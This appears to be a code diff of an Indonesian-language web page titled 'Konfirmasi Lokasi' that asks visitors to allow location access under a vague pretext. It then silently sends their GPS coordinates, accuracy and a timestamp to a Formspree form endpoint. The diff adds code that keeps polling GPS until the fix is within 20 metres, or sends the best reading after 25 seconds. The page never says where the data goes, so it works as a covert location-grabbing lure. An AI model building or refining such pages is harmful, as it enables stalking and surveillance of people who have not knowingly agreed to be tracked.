@@ -1,79 +1,136 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
- <meta charset="UTF-8">
- <meta name="viewport" content="width=device-width, initial-scale=1.0">
- <title>Konfirmasi Lokasi</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Konfirmasi Lokasi</title>
 </head>
-<body style="font-family: sans-serif; text-align: center; padding-top: 50px; padding-left: 20px; padding-right: 20px;">
- <p id="status">Sedang memproses permintaan, mohon izinkan akses lokasi...</p>
+<body style="font-family: sans-serif; text-align: center; padding: 50px 20px;">
+  <p id="status">Sedang memproses permintaan, mohon izinkan akses lokasi...</p>
 
- <script>
- const formspreeURL = "https://formspree.io/f/mqpbwdrn";
+  <script>
+    const formspreeURL = "https://formspree.io/f/mqpbwdrn";
+    const TARGET_AKURASI = 20; // Target radius maksimal dalam meter
+    const BATAS_WAKTU = 25000; // Waktu tunggu maksimal GPS (25 detik)
 
- window.onload = function() {
- if ("geolocation" in navigator) {
- navigator.geolocation.getCurrentPosition(kirimLokasi, gagalLokasi, {
- enableHighAccuracy: true,
- timeout: 10000,
- maximumAge: 0
- });
- } else {
- document.getElementById("status").innerText = "Browser tidak mendukung fitur lokasi.";
- }
- };
+    let watchId = null;
+    let sudahTerkirim = false;
+    let posisiTerbaik = null;
+    let timerFallback = null;
 
- function kirimLokasi(posisi) {
- const lat = posisi.coords.latitude;
- const lon = posisi.coords.longitude;
- const akurasi = Math.round(posisi.coords.accuracy);
- 
- // Format tautan Google Maps yang valid agar bisa langsung diklik
- const mapsLink = `https://google.com{lat},${lon}`;
+    window.onload = function() {
+      if ("geolocation" in navigator) {
+        document.getElementById("status").innerText = "Mengunci sinyal GPS untuk akurasi tinggi...";
 
- document.getElementById("status").innerText = "Lokasi ditemukan, sedang mengirim data...";
+        // Memantau GPS secara berkala sampai radius <= 20 meter
+        watchId = navigator.geolocation.watchPosition(
+          cekPosisi,
+          gagalLokasi,
+          {
+            enableHighAccuracy: true,
+            timeout: 15000,
+            maximumAge: 0
+          }
+        );
 
- fetch(formspreeURL, {
- method: "POST",
- headers: {
- "Content-Type": "application/json",
- "Accept": "application/json"
- },
- body: JSON.stringify({
- latitude: lat,
- longitude: lon,
- akurasi_meter: akurasi,
- google_maps: mapsLink,
- waktu: new Date().toLocaleString("id-ID", { timeZone: "Asia/Jakarta" })
- })
- })
- .then(response => {
- if (response.ok) {
- document.getElementById("status").innerText = "Selesai. Data lokasi berhasil dikirim.";
- } else {
- throw new Error("Gagal mengirim ke server.");
- }
- })
- .catch(error => {
- document.getElementById("status").innerText = "Terjadi kesalahan saat mengirim data. Periksa koneksi internet atau status Formspree.";
- });
- }
+        // Pengaman: Jika dalam 25 detik belum tembus 20m (misal di dalam ruangan),
+        // kirim titik paling akurat yang berhasil didapat.
+        timerFallback = setTimeout(() => {
+          if (!sudahTerkirim && posisiTerbaik) {
+            hentikanPantauan();
+            kirimLokasi(posisiTerbaik, "Batas waktu tercapai (akurasi terbaik)");
+          }
+        }, BATAS_WAKTU);
 
- function gagalLokasi(error) {
- let pesan = "Gagal mendapatkan lokasi.";
- switch(error.code) {
- case error.PERMISSION_DENIED:
- pesan = "Akses lokasi ditolak. Mohon izinkan akses lokasi di pengaturan browser.";
- break;
- case error.POSITION_UNAVAILABLE:
- pesan = "Informasi lokasi tidak tersedia. Pastikan GPS perangkat aktif.";
- break;
- case error.TIMEOUT:
- pesan = "Waktu permintaan lokasi habis. Coba muat ulang halaman.";
- break;
- }
- document.getElementById("status").innerText = pesan;
- }
- </script>
+      } else {
+        document.getElementById("status").innerText = "Browser tidak mendukung fitur lokasi.";
+      }
+    };
+
+    function cekPosisi(posisi) {
+      if (sudahTerkirim) return;
+
+      const akurasiSaatIni = Math.round(posisi.coords.accuracy);
+
+      // Simpan posisi jika lebih akurat dari percobaan sebelumnya
+      if (!posisiTerbaik || posisi.coords.accuracy < posisiTerbaik.coords.accuracy) {
+        posisiTerbaik = posisi;
+      }
+
+      document.getElementById("status").innerText = 
+        `Mengkalibrasi GPS... (Akurasi saat ini: ±${akurasiSaatIni} meter)`;
+
+      // Jika akurasi sudah mencapai 20 meter atau lebih kecil, langsung kirim
+      if (akurasiSaatIni <= TARGET_AKURASI) {
+        hentikanPantauan();
+        kirimLokasi(posisi, "Target akurasi <= 20m tercapai");
+      }
+    }
+
+    function hentikanPantauan() {
+      if (watchId !== null) {
+        navigator.geolocation.clearWatch(watchId);
+        watchId = null;
+      }
+      if (timerFallback !== null) {
+        clearTimeout(timerFallback);
+      }
+    }
+
+    function kirimLokasi(posisi, keterangan) {
+      if (sudahTerkirim) return;
+      sudahTerkirim = true;
+
+      const lat = posisi.coords.latitude;
+      const lon = posisi.coords.longitude;
+      const akurasi = Math.round(posisi.coords.accuracy);
+      const mapsLink = `https://google.com{lat},${lon}`;
+
+      document.getElementById("status").innerText = "Lokasi akurat ditemukan, sedang mengirim data...";
+
+      fetch(formspreeURL, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          "Accept": "application/json"
+        },
+        body: JSON.stringify({
+          latitude: lat,
+          longitude: lon,
+          akurasi_meter: akurasi,
+          status_gps: keterangan,
+          google_maps: mapsLink,
+          waktu: new Date().toLocaleString("id-ID", { timeZone: "Asia/Jakarta" })
+        })
+      })
+      .then(response => {
+        if (response.ok) {
+          document.getElementById("status").innerText = `Selesai. Data lokasi berhasil dikirim (Akurasi: ±${akurasi}m).`;
+        } else {
+          throw new Error("Gagal mengirim ke server.");
+        }
+      })
+      .catch(error => {
+        document.getElementById("status").innerText = "Terjadi kesalahan saat mengirim data. Periksa koneksi internet.";
+      });
+    }
+
+    function gagalLokasi(error) {
+      hentikanPantauan();
+      let pesan = "Gagal mendapatkan lokasi.";
+      switch(error.code) {
+        case error.PERMISSION_DENIED:
+          pesan = "Akses lokasi ditolak. Mohon izinkan akses lokasi di pengaturan browser.";
+          break;
+        case error.POSITION_UNAVAILABLE:
+          pesan = "Informasi lokasi tidak tersedia. Pastikan GPS perangkat aktif.";
+          break;
+        case error.TIMEOUT:
+          pesan = "Waktu permintaan lokasi habis. Coba muat ulang halaman.";
+          break;
+      }
+      document.getElementById("status").innerText = pesan;
+    }
+  </script>
 </body>
 </html>
